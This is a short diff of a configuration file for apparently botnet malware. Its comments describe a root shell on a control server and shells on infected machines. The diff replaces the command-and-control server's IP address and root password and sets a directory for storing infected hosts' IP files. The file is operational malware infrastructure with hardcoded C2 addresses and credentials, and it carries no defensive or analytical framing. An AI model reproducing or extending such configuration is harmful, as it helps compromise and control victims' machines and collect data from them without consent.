@@ -2,10 +2,10 @@
 // SERVER refers to a root shell of the control server, useful for saving data
 // HOST refers to the infected machine shell, and will be root if hidden password file is available
 
-SERVER_IP = "200.237.56.184"
+SERVER_IP = "167.10.251.246"
 SERVER_PORT = 22
 SERVER_USER = "root"
-SERVER_PASS = "Orveyoun"
+SERVER_PASS = "stuxn3t4lyf3"
 SERVER_STORAGE_DIR = "/root"
 SERVER_CMD_NAME = "cmd"
 SERVER_BOTS_DIR_NAME = "bots" // dir name to save ip files in
